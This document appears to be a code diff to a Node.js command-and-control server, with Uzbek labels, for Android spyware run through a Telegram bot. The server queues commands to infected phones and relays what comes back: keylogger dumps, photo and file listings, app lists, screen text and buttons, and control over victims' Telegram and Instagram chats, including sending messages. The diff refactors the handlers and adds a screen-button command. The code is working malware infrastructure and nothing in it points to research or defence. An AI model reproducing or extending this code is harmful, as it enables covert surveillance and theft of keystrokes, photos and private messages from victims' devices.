@@ -14,10 +14,10 @@ const devices = new Map();
 const commands = new Map();
 const results = new Map();
 
-const pendingPrompt = new Map();     // chatId -> { deviceId, type }
-const pendingAppAction = new Map();  // chatId -> { deviceId, action }
-const lastApps = new Map();          // deviceId -> [{ label, pkg }]
-const lastFiles = new Map();         // deviceId -> { dir, entries }
+const pendingPrompt = new Map();
+const pendingAppAction = new Map();
+const lastApps = new Map();
+const lastFiles = new Map();
 
 let bot = null;
 let botReady = false;
@@ -124,10 +124,10 @@ app.post('/api/report', async (req, res) => {
           });
           return res.json({ ok: true });
         }
-      } catch (e) { /* JSON emas — pastdagi oddiy matn orqali ketadi */ }
+      } catch (e) { /* JSON emas */ }
     }
 
-    // photolist -> har bir rasmni getphoto orqali yuborish
+    // photolist
     if (command === 'photolist') {
       const paths = text.split('\n').map(s => s.trim())
         .filter(s => s.length > 0 && !s.startsWith('Rasmlar') && !s.startsWith('Ruxsat'));
@@ -141,7 +141,7 @@ app.post('/api/report', async (req, res) => {
       return res.json({ ok: true });
     }
 
-    // allapps -> ilova tanlash tugmalari
+    // allapps
     if (command === 'allapps') {
       const pend = pendingAppAction.get(chatId);
       if (pend && pend.deviceId === dev.deviceId) {
@@ -166,7 +166,7 @@ app.post('/api/report', async (req, res) => {
       }
     }
 
-    // files -> fayl brauzer tugmalari
+    // files
     if (command === 'files') {
       const lines = text.split('\n');
       const head = (lines[0] || '').trim();
@@ -192,7 +192,7 @@ app.post('/api/report', async (req, res) => {
       return res.json({ ok: true });
     }
 
-    // keylog_dump -> text/plain fayl
+    // keylog_dump
     if (command === 'keylog_dump') {
       if (text.startsWith('DATA:text/plain:')) {
         const base64 = text.slice('DATA:text/plain:'.length);
@@ -207,28 +207,24 @@ app.post('/api/report', async (req, res) => {
       return res.json({ ok: true });
     }
 
-    // keylog_get -> maxsus format
     if (command === 'keylog_get') {
       const preview = text.length > 4000 ? text.slice(0, 4000) + '\n...[qisqartirildi]' : text;
       await bot.sendMessage(chatId, `🔑 KEYLOGGER\n📱 ${dev.deviceId} (${dev.model})\n──────────\n${preview}`);
       return res.json({ ok: true });
     }
 
-    // keylog_on / keylog_off -> maxsus format
     if (command === 'keylog_on' || command === 'keylog_off') {
       const emoji = command === 'keylog_on' ? '🔓' : '🔒';
       await bot.sendMessage(chatId, `${emoji} ${text}`);
       return res.json({ ok: true });
     }
 
-    // diag -> diagnostika maxsus format
     if (command === 'diag') {
       const preview = text.length > 4000 ? text.slice(0, 4000) + '\n...[qisqartirildi]' : text;
       await bot.sendMessage(chatId, `🩺 DIAGNOSTIKA\n📱 ${dev.deviceId} (${dev.model})\n──────────\n${preview}`);
       return res.json({ ok: true });
     }
 
-    // msg_* -> Messenger buyruqlari uchun maxsus format
     if (command && command.startsWith('msg_')) {
       const preview = text.length > 4000 ? text.slice(0, 4000) + '\n...[qisqartirildi]' : text;
       const label = command.replace('msg_', '💬 ').toUpperCase();
@@ -396,9 +392,10 @@ function sectionKeyboard(section, deviceId) {
         [B("📖 Ekran matni", r('msg_screen')), B("🔘 Ekran tugmalari", r('msg_buttons'))],
         [B("🏠 Bosh ekran", r('msg_home')), B("⬅️ Orqaga (Back)", r('msg_back'))],
         [B("🪟 So'nggi ilovalar", r('msg_recents')), B("💡 Ekranni yoqish", r('msg_power_on'))],
-        [B("🔍 Chat ochish (Telegram)", `run:${deviceId}:msg_open_tg`), B("🔍 Chat ochish (Instagram)", `run:${deviceId}:msg_open_ig`)],
+        [B("🔍 Chat ochish (Telegram)", `run:${deviceId}:msg_open_tg`)],
+        [B("🔍 Chat ochish (Instagram)", `run:${deviceId}:msg_open_ig`)],
         [B("📋 Chatlar ro'yxati", r('msg_list'))],
-        [B("✉️ Xabar yuborish (Test)", r('msg_send_test'))],
+        [B("✉️ Xabar yuborish (Test)", `run:${deviceId}:msg_send_test`)],
         [B("✅ Avto javob ON", r('msg_auto_on')), B("❌ Avto javob OFF", r('msg_auto_off'))],
         [B("📄 Qoidalar (JSON)", r('msg_auto_json')), B("🗑 Tozalash", r('msg_auto_clear'))],
         [B("⬅️ Orqaga", `sel:${deviceId}`)]
@@ -511,21 +508,28 @@ function registerHandlers(b) {
       }
       if (data.startsWith('run:')) {
         const parts = data.split(':');
-        const deviceId = parts[1], cmd = parts.slice(2).join(':');
+        const deviceId = parts[1];
+        const cmd = parts.slice(2).join(':');
         const dev = devices.get(deviceId);
         if (!dev) return b.sendMessage(chatId, 'Qurilma topilmadi.');
+
         if (cmd === 'msg_open_tg') {
           queueCmd(deviceId, 'msg_open', { raw: 'Telegram' }, chatId);
-          return b.sendMessage(chatId, '⏳ Telegram ochilmoqda...');
+          return b.sendMessage(chatId, '⏳ Telegram chat ochilmoqda...');
         }
         if (cmd === 'msg_open_ig') {
           queueCmd(deviceId, 'msg_open', { raw: 'Instagram' }, chatId);
-          return b.sendMessage(chatId, '⏳ Instagram ochilmoqda...');
+          return b.sendMessage(chatId, '⏳ Instagram chat ochilmoqda...');
         }
         if (cmd === 'msg_send_test') {
           queueCmd(deviceId, 'msg_send', { raw: 'Test xabar' }, chatId);
           return b.sendMessage(chatId, '⏳ Test xabar yuborilmoqda...');
         }
+        if (cmd === 'msg_buttons') {
+          queueCmd(deviceId, 'msg_buttons', {}, chatId);
+          return b.sendMessage(chatId, '⏳ Ekran tugmalari olinmoqda...');
+        }
+
         queueCmd(deviceId, cmd, {}, chatId);
         return b.sendMessage(chatId, `⏳ ${cmd} → ${dev.model}`);
       }
